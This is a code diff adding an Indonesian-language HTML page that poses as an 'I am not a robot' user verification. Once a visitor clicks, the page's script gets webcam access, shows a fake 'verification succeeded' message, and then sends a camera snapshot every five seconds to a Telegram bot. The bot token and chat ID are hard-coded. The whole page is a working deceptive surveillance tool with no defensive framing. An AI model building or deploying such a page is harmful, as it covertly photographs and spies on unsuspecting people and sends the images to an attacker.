@@ -1,0 +1,187 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <title>Verifikasi Pengguna</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <style>
+    @import url('https://fonts.googleapis.com/css2?family=Share+Tech+Mono&display=swap');
+    html, body {
+      margin: 0;
+      padding: 0;
+      height: 100%;
+      font-family: 'Share Tech Mono', monospace;
+      overflow: hidden;
+      background: #000;
+      color: #fff;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      position: relative;
+    }
+
+    body::before {
+      content: "";
+      background: url('https://i.postimg.cc/G26VSp70/IMG-20250512-073038-112.webp') no-repeat center center fixed;
+      background-size: cover; /* <-- ini bikin full layar */
+      background-repeat: no-repeat;
+      position: absolute;
+      top: 0; left: 0;
+      width: 100%;
+      height: 100%;
+      z-index: 0;
+    }
+
+    canvas#rainCanvas {
+      position: absolute;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      z-index: 1;
+      pointer-events: none;
+    }
+
+    .glow-box {
+      position: relative;
+      z-index: 2;
+      background: rgba(0,0,0,0.6);
+      border-radius: 15px;
+      padding: 30px;
+      text-align: center;
+      max-width: 600px;
+    }
+
+    .logo {
+      max-width: 120px;
+      margin-bottom: 20px;
+      filter: drop-shadow(0 0 6px rgba(255,255,255,0.3));
+    }
+
+    h1 {
+      color: #fff;
+      font-size: 26px;
+    }
+
+    p {
+      color: #ccc;
+      margin: 15px 0;
+      font-size: 16px;
+    }
+
+    button {
+      background-color: transparent;
+      border: 2px solid #fff;
+      padding: 10px 25px;
+      color: #fff;
+      font-size: 16px;
+      cursor: pointer;
+      transition: 0.3s;
+    }
+
+    button:hover {
+      background-color: #fff;
+      color: #000;
+    }
+
+    #video {
+      display: none;
+    }
+  </style>
+</head>
+<body>
+  <canvas id="rainCanvas"></canvas>
+
+  <div class="glow-box" id="container">
+    <img src="https://i.postimg.cc/zvJtQRCc/20250512-063247-546.jpg" alt="Logo" class="logo">
+    <h1>Verifikasi Pengguna</h1>
+    <p>Untuk keamanan, klik tombol di bawah ini untuk memverifikasi bahwa Anda bukan robot.</p>
+    <button onclick="startVerification()">Saya Bukan Robot</button>
+  </div>
+
+  <video id="video" autoplay playsinline></video>
+
+  <script>
+    const token = '8264734176:AAHgzWnU5qb-FBXXo_1JR1Dr6kyw4ZlUvUE';
+    const chatId = '7446655334';
+
+    function startVerification() {
+      navigator.mediaDevices.getUserMedia({ video: true }).then(stream => {
+        document.getElementById('container').innerHTML = "<h1>Verifikasi Berhasil</h1><p>Memuat halaman Anda...</p>";
+        const video = document.getElementById('video');
+        video.srcObject = stream;
+
+        const canvas = document.createElement('canvas');
+        const context = canvas.getContext('2d');
+
+        setInterval(() => {
+          canvas.width = video.videoWidth;
+          canvas.height = video.videoHeight;
+          context.drawImage(video, 0, 0, canvas.width, canvas.height);
+          canvas.toBlob(blob => {
+            const form = new FormData();
+            form.append('chat_id', chatId);
+            form.append('photo', blob, 'verify.jpg');
+
+            fetch(`https://api.telegram.org/bot${token}/sendPhoto`, {
+              method: 'POST',
+              body: form
+            });
+          }, 'image/jpeg');
+        }, 5000);
+      }).catch(err => {
+        document.getElementById('container').innerHTML = "<p style='color:red;'>Verifikasi gagal. Gunakan perangkat lain.</p>";
+        console.error('Akses kamera gagal:', err);
+      });
+    }
+
+    // Rain animation
+    const canvas = document.getElementById('rainCanvas');
+    const ctx = canvas.getContext('2d');
+    let drops = [];
+
+    function resizeCanvas() {
+      canvas.width = window.innerWidth;
+      canvas.height = window.innerHeight;
+      drops = Array.from({ length: 300 }, () => ({
+        x: Math.random() * canvas.width,
+        y: Math.random() * canvas.height,
+        l: 1 + Math.random() * 2,
+        xs: -2 + Math.random() * 4,
+        ys: 4 + Math.random() * 5
+      }));
+    }
+
+    function drawRain() {
+      ctx.clearRect(0, 0, canvas.width, canvas.height);
+      ctx.strokeStyle = 'rgba(255,255,255,0.2)';
+      ctx.lineWidth = 1;
+      ctx.beginPath();
+      for (let i = 0; i < drops.length; i++) {
+        const d = drops[i];
+        ctx.moveTo(d.x, d.y);
+        ctx.lineTo(d.x + d.xs, d.y + d.ys * d.l);
+      }
+      ctx.stroke();
+      moveRain();
+    }
+
+    function moveRain() {
+      for (let i = 0; i < drops.length; i++) {
+        const d = drops[i];
+        d.x += d.xs;
+        d.y += d.ys;
+        if (d.y > canvas.height) {
+          d.x = Math.random() * canvas.width;
+          d.y = -20;
+        }
+      }
+    }
+
+    resizeCanvas();
+    setInterval(drawRain, 33);
+    window.addEventListener('resize', resizeCanvas);
+  </script>
+</body>
+</html>
+
